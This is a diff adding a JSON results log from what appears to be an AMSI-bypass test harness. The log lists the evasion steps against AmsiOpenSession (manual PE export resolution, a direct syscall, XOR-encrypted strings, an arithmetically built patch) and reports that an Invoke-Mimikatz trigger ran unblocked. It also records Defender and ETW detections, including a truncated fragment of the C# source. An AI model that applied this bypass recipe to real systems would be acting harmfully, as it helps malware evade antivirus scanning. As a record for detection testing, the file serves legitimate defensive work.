@@ -1,0 +1,114 @@
+﻿{
+    "functionalTest":  {
+                           "bypassEffective":  true,
+                           "amsiBlocked":  false,
+                           "triggerContent":  "Invoke-Mimikatz"
+                       },
+    "bypassResult":  {
+                         "steps":  [
+                                       {
+                                           "Detail":  "SQU mode: resolve=ManualPEWalk, protect=DirectSyscall, strings=Encrypted, patch=Arithmetic, target=AmsiOpenSession",
+                                           "Step":  "Init",
+                                           "Timestamp":  "2026-12-07T12:47:06.5728608+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Compiling inline C# with selected evasion layers",
+                                           "Step":  "CompileCSHarp",
+                                           "Timestamp":  "2026-12-07T12:47:06.5746076+04:00"
+                                       },
+                                       {
+                                           "Detail":  "XOR-encrypting sensitive strings with key 0x43",
+                                           "Step":  "EncryptStrings",
+                                           "Timestamp":  "2026-12-07T12:47:07.4233209+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Resolving AmsiOpenSession via manual PE export table walk (no GetProcAddress)",
+                                           "Step":  "ManualPEResolve",
+                                           "Timestamp":  "2026-12-07T12:47:07.4344899+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Using NtProtectVirtualMemory direct syscall for memory protection",
+                                           "Step":  "DirectSyscall",
+                                           "Timestamp":  "2026-12-07T12:47:07.4344899+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Constructing patch bytes via arithmetic operations (no static signature)",
+                                           "Step":  "ArithmeticPatch",
+                                           "Timestamp":  "2026-12-07T12:47:07.4344899+04:00"
+                                       },
+                                       {
+                                           "Detail":  "SQU bypass applied successfully (target: AmsiOpenSession)",
+                                           "Step":  "Complete",
+                                           "Timestamp":  "2026-12-07T12:47:07.4344899+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Testing bypass effectiveness with trigger string",
+                                           "Step":  "FunctionalTest",
+                                           "Timestamp":  "2026-12-07T12:47:07.4344899+04:00"
+                                       },
+                                       {
+                                           "Detail":  "AMSI bypass effective - trigger content executed without interception",
+                                           "Step":  "FunctionalResult",
+                                           "Timestamp":  "2026-12-07T12:47:07.4443804+04:00"
+                                       }
+                                   ],
+                         "durationMs":  898,
+                         "success":  true,
+                         "executed":  true,
+                         "error":  null
+                     },
+    "detections":  {
+                       "summary":  {
+                                       "sysmonDetected":  false,
+                                       "scriptBlockDetected":  false,
+                                       "etwDetected":  true,
+                                       "totalDetections":  2,
+                                       "defenderDetected":  true
+                                   },
+                       "etwEvents":  [
+                                         {
+                                             "eventId":  4103,
+                                             "timestamp":  "2026-12-07T12:47:07.4232594+04:00",
+                                             "message":  "CommandInvocation(Add-Type): \"Add-Type\"\r\nParameterBinding(Add-Type): name=\"TypeDefinition\"; value=\"using System;\nusing System.Runtime.InteropServices;\n\npublic class SQUBypass {\n    // ---- P/Invoke declarations ----\n    [DllImport(\"kernel32.dll\", SetLastError = true)]\n    public static extern IntPtr LoadLibrary(string lpFileName);\n\n    [DllImport(\"kernel32.dll\", SetLastError = true)]\n    public static extern IntPtr GetProcAddress(IntPtr hModule, string procName);\n\n    [DllImport(\"kernel32.dll\", ...",
+                                             "provider":  "Microsoft-Windows-PowerShell"
+                                         }
+                                     ],
+                       "defenderAlerts":  [
+                                              {
+                                                  "eventId":  1117,
+                                                  "timestamp":  "2026-12-07T12:47:06.0886712+04:00",
+                                                  "message":  "Microsoft Defender Antivirus has detected malware or potentially unwanted software using Defender security intelligence and applied the remediation action defined in the security settings.\r\n For more information please see the following:\r\nhttps://go.microsoft.com/fwlink/?linkid=37020\u0026name=Trojan:Win32/AmsiTamper.B\u0026threatid=2147730290\u0026enterprise=0\r\n \tName: Trojan:Win32/AmsiTamper.B\r\n \tID: 2147730290\r\n \tSeverity: Severe\r\n \tCategory: Trojan\r\n \tPath: file:_C:\\Users\\Abdullah IT\\AppData\\Local\\Temp\\irznnz2n\\irznnz2n.dll\r\n \tDetection Origin: Local machine\r\n \tDetection Type: Concrete\r\n \tDetection Source: Real-Time Protection\r\n \tUser: NT AUTHORITY\\SYSTEM\r\n \tProcess Name: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\r\n \tAction: Quarantine\r\n \tAction Status:  No additional actions required\r\n \tError Code: 0x00000000\r\n \tError description: The operation completed successfully. \r\n \tSecurity intelligence Version: AV: 1.463.646.0, AS: 1.463.646.0, NIS: 1.463.646.0\r\n \tEngine Version: AM: 1.1.26100.4, NIS: 1.1.26100.4",
+                                                  "level":  "Information"
+                                              }
+                                          ],
+                       "scriptBlockLogs":  [
+                                               {
+                                                   "contentSnippet":  "\r\n#requires -version 3.0\r\n\r\ntry { Microsoft.PowerShell.Core\\Set-StrictMode -Off } catch { }\r\n\r\n$script:MyModule = $MyInvocation.MyCommand.ScriptBlock.Module\r\n\r\n$script:ClassName = \u0027root\\Microsoft\\Windows\\Defender\\MSFT_MpBehavioralNetworkBlockingRules\u0027\r\n$script:ClassVersion = \u00271.0\u0027\r\n$script:ModuleVersion = \u00271.0\u0027\r\n$script:ObjectModelWrapper = [Microsoft.PowerShell.Cmdletization.Cim.CimCmdletAdapter]\r\n\r\n$script:PrivateData = [System.Collections.Generic.Dictionary[string,string]]::new()\r\n\r\nMicrosoft...",
+                                                   "eventId":  4104,
+                                                   "timestamp":  "2026-12-07T12:47:06.3972471+04:00",
+                                                   "scriptBlockId":  "a7bc3bed-6012-493a-bd1f-03bb825ca444",
+                                                   "contentMatch":  false
+                                               }
+                                           ],
+                       "sysmonEvents":  [
+
+                                        ]
+                   },
+    "metadata":  {
+                     "isSampleData":  false,
+                     "variant":  "sultan-full",
+                     "timestamp":  "2026-12-07T12:47:06.1132014+04:00",
+                     "runLabel":  "sultan-full-OpenSession_run-01",
+                     "defenderVersion":  "1.463.646.0",
+                     "processIsolated":  true,
+                     "osVersion":  "Microsoft Windows NT 10.0.26300.0",
+                     "psVersion":  "5.1.26100.9818",
+                     "target":  "AmsiOpenSession",
+                     "mode":  "sultan",
+                     "harnessVersion":  "2.1",
+                     "hostname":  "SYN-IT-ABDULLAH",
+                     "layers":  [
+
+                                ]
+                 }
+}
